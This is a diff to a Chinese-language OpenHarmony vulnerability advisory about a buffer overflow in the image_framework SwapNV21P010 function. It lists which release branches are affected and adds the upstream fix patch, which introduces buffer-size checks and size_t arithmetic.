+**影响的代码模块**：foundation/multimedia/image_framework
+
+**影响的功能模块**：foundation/multimedia/image_framework · frameworks/innerkitsimpl/converter/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: ✅ fixed（分支实证：该分支基线已含修复）
+
+（本案例 6 分支：affected 4 = 符号探测 4；not_affected 1；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-在 `SwapNV21P010` 中校验 `destInfo.buffer != nullptr` 及非 DMA 分配时 `destInfo.bufferSize >= midBufferSize`，不满足返回 false；midBufferSize 乘法提升到 `size_t`（与 master ec5bd934 修复一致；补丁 `cases/image_p010_swap_bufsize_oob/patch.diff`，镜像 `patches/image_p010_swap_bufsize_oob.patch`）：
+在 SwapNV21P010 计算 midBufferSize 后校验 `destInfo.buffer != nullptr` 及 `destInfo.allocType != AllocatorType::DMA_ALLOC && destInfo.bufferSize < midBufferSize` 时返回 false，同时把 midBufferSize 乘法提升为 size_t（与上游 master ec5bd934 修复一致）；补丁见 cases/image_p010_swap_bufsize_oob/patch.diff（镜像 patches/image_p010_swap_bufsize_oob.patch）。
 
-```cpp
-size_t uvPlaneHeight = (static_cast<size_t>(destInfo.height) + 1) / TWO_SLICES;
-size_t midBufferSize = (static_cast<size_t>(destInfo.yStride) * destInfo.height +
-                        static_cast<size_t>(destInfo.uvStride) * uvPlaneHeight) * TWO_SLICES;
-if (destInfo.buffer == nullptr ||
-    (destInfo.allocType != AllocatorType::DMA_ALLOC && destInfo.bufferSize < midBufferSize)) {
-    IMAGE_LOGE("Destination buffer is too small, need:%{public}zu actual:%{public}u",
-        midBufferSize, destInfo.bufferSize);
-    return false;
-}
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/image_format_convert_utils.cpp
++++ b/foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/image_format_convert_utils.cpp
+@@ -371,10 +371,17 @@
+ 
+ static bool SwapNV21P010(DestConvertInfo &destInfo)
+ {
+-    size_t midBufferSize = (destInfo.yStride * destInfo.height +
+-                            destInfo.uvStride * ((destInfo.height + 1) / TWO_SLICES)) * TWO_SLICES;
++    size_t uvPlaneHeight = (static_cast<size_t>(destInfo.height) + 1) / TWO_SLICES;
++    size_t midBufferSize = (static_cast<size_t>(destInfo.yStride) * destInfo.height +
++                            static_cast<size_t>(destInfo.uvStride) * uvPlaneHeight) * TWO_SLICES;
+     if (midBufferSize == 0 || midBufferSize > PIXEL_MAP_MAX_RAM_SIZE) {
+         IMAGE_LOGE("Invalid destination buffer size calculation!");
++        return false;
++    }
++    if (destInfo.buffer == nullptr ||
++        (destInfo.allocType != AllocatorType::DMA_ALLOC && destInfo.bufferSize < midBufferSize)) {
++        IMAGE_LOGE("Destination buffer is too small, need:%{public}zu actual:%{public}u",
++            midBufferSize, destInfo.bufferSize);
+         return false;
+     }
+     uint8_t *midBuffer = nullptr;
+
 ```
 
 ---
